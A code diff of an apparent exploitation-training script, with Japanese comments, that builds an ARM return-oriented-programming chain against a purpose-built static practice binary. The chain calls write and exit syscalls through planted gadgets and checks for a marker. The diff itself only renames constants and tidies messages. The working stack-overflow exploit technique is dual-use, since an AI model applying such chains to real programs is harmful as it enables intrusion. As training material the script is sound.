@@ -13,23 +13,26 @@
 戻れないが、`svc #0` を使うチェーンは `lr` を必要としない。Lv4 で多段が組めなかった
 制約を、静的リンクでは syscall 直叩きで回避している。
 """
-from .common import *  # noqa: F401,F403
+from .common import *
 
 from . import marker as stage_marker
 
 MARKER = stage_marker(20).encode()
+__NR_WRITE = 4
+__NR_EXIT = 1
+OUT_TAIL = 200
 
 
 def run() -> bool:
     from pwn import ELF
 
-    elf = ELF("./hello_armhf_static", checksec=False)
+    elf = ELF(binary("hello_armhf_static"), checksec=False)
     try:
         pop = elf.symbols["armhf_pop_syscall"]
         svc = elf.symbols["armhf_svc_continue"]
         msg = elf.symbols["armhf_msg_lv20"]
     except KeyError as e:
-        log.failure(f"ガジェットが無い（make armhf した？）: {e}")
+        log.failure(f"ガジェットが無い（make armhf で作り直すこと）: {e}")
         return False
     log.info(f"pop={pop:#x} svc={svc:#x} msg={msg:#x}")
 
@@ -40,9 +43,9 @@ def run() -> bool:
 
     chain = flat_arch(
         b"A" * OFF_PC,
-        p32(pop), p32(1), p32(msg), p32(len(MARKER)), p32(4),   # write(1, msg, 15)
+        p32(pop), p32(1), p32(msg), p32(len(MARKER)), p32(__NR_WRITE),  # write(1, msg, len)
         p32(svc),
-        p32(7), p32(1),                                          # exit(7)
+        p32(7), p32(__NR_EXIT),                                         # exit(7)
         p32(svc),
     )
     io = spawn("hello_armhf_static")
@@ -53,7 +56,7 @@ def run() -> bool:
     io.close()
 
     if MARKER not in out or rc != 7:
-        log.failure(f"write/exit が効いていない（rc={rc}）: {out[-100:]!r}")
+        log.failure(f"write/exit が効いていない（rc={rc}）: {out[-OUT_TAIL:]!r}")
         return False
     log.info(f"write で marker が出て exit(7) した（rc={rc}）")
     print(MARKER.decode())
